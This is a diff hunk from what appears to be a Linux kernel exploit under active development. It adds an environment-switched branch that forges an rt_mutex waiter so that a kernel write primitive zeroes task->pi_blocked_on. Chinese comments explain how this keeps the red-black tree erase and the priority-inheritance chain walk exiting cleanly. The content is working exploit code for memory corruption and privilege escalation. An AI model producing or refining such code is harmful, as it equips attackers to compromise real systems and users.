@@ -2761,7 +2761,15 @@ static void stamp_waiter(void)
                 ? (uint64_t)strtoull(getenv("G12_SENTINEL"), NULL, 0)   /* ★A582: 唯一哨兵，自证落地 */
                 : 0;      /* waiter.rb_right = 0（内核只读用户缓冲，不回写 family） */
             *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
-            if (getenv("G12_LEAFZERO_SCRATCH")) {   /* ★A590b: leaf-zero 但目标 = 自家喷涂页（无害诊断） */
+            if (getenv("G12_NULL_PBO")) {   /* ★A606: leaf-zero 写 0 到 task->pi_blocked_on(0x8F8)
+                                             * pc=0 ⇒ rb_erase_cached 走 +0x128 干净返回；
+                                             * 写进去的 0 正好清掉悬垂指针 ⇒ chain 在 +0x608 看到 NULL、
+                                             * next_lock=0 ⇒ 从 +0x648 干净退出。 */
+                *(uint64_t *)(buf + 0x80) = 0;
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_task + 0x8f8ULL;
+                { char _cb6[128]; snprintf(_cb6, sizeof _cb6, "nullpbo tgt=%llx pc=0",
+                    (unsigned long long)((uint64_t)g_task + 0x8f8ULL)); mark(_cb6); }
+            } else if (getenv("G12_LEAFZERO_SCRATCH")) {   /* ★A590b: leaf-zero 但目标 = 自家喷涂页（无害诊断） */
                 *(uint64_t *)(buf + 0x80) = 0;
                 *(uint64_t *)(buf + 0x90) = _bufa + 0xE0UL;
                 { char _cb4[128]; snprintf(_cb4, sizeof _cb4, "leafzero-scratch tgt=%llx",
